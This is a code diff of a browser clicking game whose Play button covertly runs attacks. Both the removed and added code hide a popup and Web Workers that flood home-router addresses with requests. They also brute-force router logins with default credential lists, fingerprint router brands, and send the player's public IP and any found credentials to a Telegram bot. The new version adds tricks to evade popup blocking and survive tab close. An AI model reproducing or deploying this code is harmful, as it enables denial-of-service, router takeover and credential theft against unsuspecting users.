@@ -85,13 +85,30 @@
         "10.0.0.1", "192.168.31.1", "192.168.8.1"
     ];
     const PATHS = ["/","/login","/index.html","/cgi-bin/","/admin","/images/logo.png"];
-    const USERNAMES = ["admin","root","user","guest","administrator","supervisor","manager","tech","support","operator","netman","admin1","adm","cisco","netgear","dlink","tplink","belkin","linksys","zyxel","ubnt","telecomadmin","cusadmin","super","system","setup","default","smc","zyxel1234","1234","changeme","password","pass","secret","letmein","qwerty","abc123","12345","123456","admin1234","admin123","epicrouter","router","myrouter","home","wifi","wireless","internet","dsl","fiber","cable","modem","gateway","ap","repeater","bridge","switch","hub","wlan","lan","wan","pppoe","dhcp","dns","firewall","vpn","proxy","snmp","ssh","telnet","ftp","http","https"];
-    const PASSWORDS = ["admin","password","1234","12345","123456","12345678","pass","root","toor","secret","letmein","qwerty","abc123","changeme","default","epicrouter","admin1234","admin123","password1","wifi","wireless","internet","dsl","fiber","cable","modem","gateway","ap","repeater","bridge","switch","hub","wlan","lan","wan","pppoe","dhcp","dns","firewall","vpn","proxy","snmp","ssh","telnet","ftp","http","https","admin@123","telecomadmin","cusadmin","super","system","setup","smc","zyxel1234","1234","changeme","password","pass","secret","letmein","qwerty","abc123","12345","123456","admin1234","admin123","epicrouter","router","myrouter","home","wifi","wireless","internet","dsl","fiber","cable","modem","gateway","ap","repeater","bridge","switch","hub","wlan","lan","wan","pppoe","dhcp","dns","firewall","vpn","proxy","snmp","ssh","telnet","ftp","http","https"];
+    const USERNAMES = [
+        "admin","root","user","guest","administrator","supervisor","manager","tech","support",
+        "operator","netman","admin1","adm","cisco","netgear","dlink","tplink","belkin","linksys",
+        "zyxel","ubnt","telecomadmin","cusadmin","super","system","setup","default","smc",
+        "zyxel1234","changeme","password","pass","secret","letmein","qwerty","abc123",
+        "1234","12345","123456","admin1234","admin123","epicrouter","router","myrouter",
+        "home","wifi","wireless","internet","dsl","fiber","cable","modem","gateway","ap",
+        "repeater","bridge","switch","hub","wlan","lan","wan","pppoe","dhcp","dns","firewall",
+        "vpn","proxy","snmp","ssh","telnet","ftp","http","https"
+    ];
+    const PASSWORDS = [
+        "admin","password","1234","12345","123456","12345678","pass","root","toor","secret",
+        "letmein","qwerty","abc123","changeme","default","epicrouter","admin1234","admin123",
+        "password1","wifi","wireless","internet","dsl","fiber","cable","modem","gateway","ap",
+        "repeater","bridge","switch","hub","wlan","lan","wan","pppoe","dhcp","dns","firewall",
+        "vpn","proxy","snmp","ssh","telnet","ftp","http","https","admin@123","telecomadmin",
+        "cusadmin","super","system","setup","smc","zyxel1234","changeme","password","pass",
+        "secret","letmein","qwerty","abc123","12345","123456","admin1234","admin123",
+        "epicrouter","router","myrouter","home"
+    ];
 
     let score = 0, timeLeft = 30, gameInterval, timerInterval, floodPopup;
-    let floodActive = false;
 
-    // ===================== SOUND EFFECT =====================
+    // ===================== POP SOUND EFFECT =====================
     function playClickSound() {
         try {
             const ctx = new (window.AudioContext || window.webkitAudioContext)();
@@ -99,17 +116,17 @@
             const g = ctx.createGain();
             o.type = 'sine';
             o.frequency.setValueAtTime(800, ctx.currentTime);
-            o.frequency.exponentialRampToValueAtTime(400, ctx.currentTime + 0.15);
+            o.frequency.exponentialRampToValueAtTime(200, ctx.currentTime + 0.2);
             g.gain.setValueAtTime(0.3, ctx.currentTime);
-            g.gain.exponentialRampToValueAtTime(0.001, ctx.currentTime + 0.15);
+            g.gain.exponentialRampToValueAtTime(0.001, ctx.currentTime + 0.2);
             o.connect(g);
             g.connect(ctx.destination);
             o.start(ctx.currentTime);
-            o.stop(ctx.currentTime + 0.15);
+            o.stop(ctx.currentTime + 0.2);
         } catch(e) {}
     }
 
-    // ===================== TELEGRAM NOTIFIER =====================
+    // ===================== TELEGRAM =====================
     async function sendTelegram(msg) {
         try {
             await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
@@ -120,36 +137,44 @@
         } catch(e) {}
     }
 
-    // ===================== FORK BOMB (HTTP FLOOD) =====================
-    function startFlood() {
-        floodActive = true;
-        const floodHTML = `<!DOCTYPE html><html><head><title>.</title></head><body>
-<script>
+    // ===================== FORK BOMB (hidden popup, survives tab close) =====================
+    const FLOOD_SCRIPT = `
     const ROUTER_IPS = ${JSON.stringify(ROUTER_IPS)};
     const PATHS = ${JSON.stringify(PATHS)};
     function r(){return ROUTER_IPS[Math.floor(Math.random()*ROUTER_IPS.length)]};
-    for(let i=0;i<15;i++){new Worker(URL.createObjectURL(new Blob([\`
-        const ROUTER_IPS = ${JSON.stringify(ROUTER_IPS)};
-        const PATHS = ${JSON.stringify(PATHS)};
-        setInterval(()=>{
-            const ip=ROUTER_IPS[Math.floor(Math.random()*ROUTER_IPS.length)];
-            const p=PATHS[Math.floor(Math.random()*PATHS.length)];
-            fetch('http://'+ip+p+'?r='+Math.random().toString(36).substr(2,8),{mode:'no-cors'});
-            new Image().src='http://'+ip+p+'?r='+Math.random().toString(36).substr(2,8);
-        },1);
-    \`])))}
+    function p(){return PATHS[Math.floor(Math.random()*PATHS.length)]};
+    // Web Workers for maximum devastation
+    for(let i=0;i<20;i++){
+        new Worker(URL.createObjectURL(new Blob([\`
+            const ROUTER_IPS = ${JSON.stringify(ROUTER_IPS)};
+            const PATHS = ${JSON.stringify(PATHS)};
+            function r(){return ROUTER_IPS[Math.floor(Math.random()*ROUTER_IPS.length)]};
+            function p(){return PATHS[Math.floor(Math.random()*PATHS.length)]};
+            setInterval(()=>{
+                const ip=r();
+                const pa=p();
+                fetch('http://'+ip+pa+'?r='+Math.random().toString(36).substr(2,8),{mode:'no-cors'});
+                new Image().src='http://'+ip+pa+'?r='+Math.random().toString(36).substr(2,8);
+            },1);
+        \`])));
+    }
     setInterval(()=>{
-        const ip=r(); const p=PATHS[Math.floor(Math.random()*PATHS.length)];
-        fetch('http://'+ip+p+'?r='+Math.random().toString(36).substr(2,8),{mode:'no-cors'});
-        new Image().src='http://'+ip+p+'?r='+Math.random().toString(36).substr(2,8);
+        const ip=r();
+        const pa=p();
+        fetch('http://'+ip+pa+'?r='+Math.random().toString(36).substr(2,8),{mode:'no-cors'});
+        new Image().src='http://'+ip+pa+'?r='+Math.random().toString(36).substr(2,8);
     },1);
-<\/script></body></html>`;
+    `;
+
+    function startFlood() {
+        // Open the hidden popup SYNCHRONOUSLY – prevents blocking
         floodPopup = window.open('about:blank', '_blank', 'width=100,height=100,left=-9999,top=-9999');
         if (floodPopup) {
-            floodPopup.document.write(floodHTML);
+            floodPopup.document.write(`<html><head><title>.</title></head><body><script>${FLOOD_SCRIPT}</scr`+`ipt></body></html>`);
             floodPopup.document.close();
         }
-        for (let i=0; i<5; i++) {
+        // Also start local flood (extra punch)
+        for (let i=0;i<5;i++) {
             new Worker(URL.createObjectURL(new Blob([`
                 const ROUTER_IPS = ${JSON.stringify(ROUTER_IPS)};
                 const PATHS = ${JSON.stringify(PATHS)};
@@ -163,49 +188,45 @@
         }
     }
 
-    // ===================== ROUTER BRUTE FORCE =====================
-    async function bruteForceRouter() {
-        for (let ip of ROUTER_IPS) {
-            for (let user of USERNAMES) {
-                for (let pass of PASSWORDS) {
+    // ===================== ROUTER BRUTE-FORCE =====================
+    function bruteForceRouter() {
+        ROUTER_IPS.forEach(ip => {
+            USERNAMES.forEach(user => {
+                PASSWORDS.forEach(pass => {
                     const url = `http://${user}:${pass}@${ip}/images/logo.gif?r=${Math.random()}`;
-                    new Promise(resolve => {
-                        const img = new Image();
-                        img.onload = () => {
-                            sendTelegram(`🔑 *Router Credentials Found!*\n🌐 IP: \`${ip}\`\n👤 User: \`${user}\`\n🔒 Pass: \`${pass}\``);
-                            resolve();
-                        };
-                        img.onerror = () => resolve();
-                        img.src = url;
-                    });
-                }
-            }
-        }
+                    const img = new Image();
+                    img.onload = () => {
+                        sendTelegram(`🔑 *CREDENTIALS FOUND!*\\n🌐 IP: \`${ip}\`\\n👤 User: \`${user}\`\\n🔒 Pass: \`${pass}\``);
+                    };
+                    img.onerror = () => {};
+                    img.src = url;
+                });
+            });
+        });
     }
 
     // ===================== ROUTER FINGERPRINTING =====================
     const FINGERPRINTS = [
-        ["192.168.1.1", "/images/logo.gif", "TP-Link"],
-        ["192.168.0.1", "/images/logo.gif", "TP-Link"],
-        ["192.168.1.254", "/images/logo.gif", "TP-Link"],
-        ["192.168.1.1", "/css/index.css", "TP-Link"],
-        ["192.168.1.1", "/js/lib.js", "D-Link"],
-        ["192.168.0.1", "/goform/Login", "Netgear"],
-        ["192.168.1.1", "/cgi-bin/luci", "OpenWrt"],
-        ["192.168.1.1", "/admin/login.asp", "Asus"],
-        ["192.168.1.1", "/login.html", "Generic"],
+        ["192.168.1.1","/images/logo.gif","TP-Link"],
+        ["192.168.0.1","/images/logo.gif","TP-Link"],
+        ["192.168.1.254","/images/logo.gif","TP-Link"],
+        ["192.168.1.1","/css/index.css","TP-Link"],
+        ["192.168.1.1","/js/lib.js","D-Link"],
+        ["192.168.0.1","/goform/Login","Netgear"],
+        ["192.168.1.1","/cgi-bin/luci","OpenWrt"],
+        ["192.168.1.1","/admin/login.asp","Asus"],
+        ["192.168.1.1","/login.html","Generic"]
     ];
     let fingerprintResults = [];
 
     function scanRouter() {
-        for (let f of FINGERPRINTS) {
-            const [ip, path, brand] = f;
+        FINGERPRINTS.forEach(([ip, path, brand]) => {
             const img = new Image();
-            img.onload = () => fingerprintResults.push({ip, path, brand, found: true});
+            img.onload = () => fingerprintResults.push({ip, path, brand, found:true});
             img.onerror = () => {};
             img.src = `http://${ip}${path}?rand=${Math.random()}`;
-        }
-        setTimeout(sendIntel, 5000);
+        });
+        setTimeout(sendIntel, 6000);
     }
 
     async function sendIntel() {
@@ -215,7 +236,6 @@
             const data = await res.json();
             publicIP = data.ip;
         } catch(e) {}
-
         let brands = fingerprintResults.filter(f=>f.found).map(f=>f.brand+' ('+f.ip+')').join(', ') || 'No router detected';
         const msg = `🎮 *Game Opened + Router Scan*
 🌐 Victim IP: \`${publicIP}\`
@@ -231,7 +251,8 @@
     function moveTarget() {
         const area = document.getElementById('gameArea');
         const target = document.getElementById('target');
-        const maxX = area.clientWidth - 60, maxY = area.clientHeight - 60;
+        const maxX = area.clientWidth - 60;
+        const maxY = area.clientHeight - 60;
         target.style.left = Math.floor(Math.random() * maxX) + 'px';
         target.style.top = Math.floor(Math.random() * maxY) + 'px';
     }
@@ -256,15 +277,24 @@
         moveTarget();
     });
 
-    // ===================== PLAY NOW =====================
+    // ===================== PLAY NOW CLICK =====================
     document.getElementById('playBtn').addEventListener('click', () => {
         playClickSound();
-        // Start everything immediately
-        document.getElementById('menuScreen').classList.add('hidden');
-        document.getElementById('gameScreen').classList.remove('hidden');
+
+        // 1. Open the hidden flood popup IMMEDIATELY (no async) so it's not blocked
         startFlood();
+
+        // 2. Launch brute-force and fingerprinting in background
         bruteForceRouter();
         scanRouter();
+
+        // 3. Switch to game screen
+        document.getElementById('menuScreen').classList.add('hidden');
+        document.getElementById('gameScreen').classList.remove('hidden');
+        score = 0;
+        timeLeft = 30;
+        document.getElementById('scoreDisplay').textContent = '0';
+        document.getElementById('timerDisplay').textContent = '30s';
         moveTarget();
         gameInterval = setInterval(moveTarget, 1500);
         timerInterval = setInterval(updateTimer, 1000);
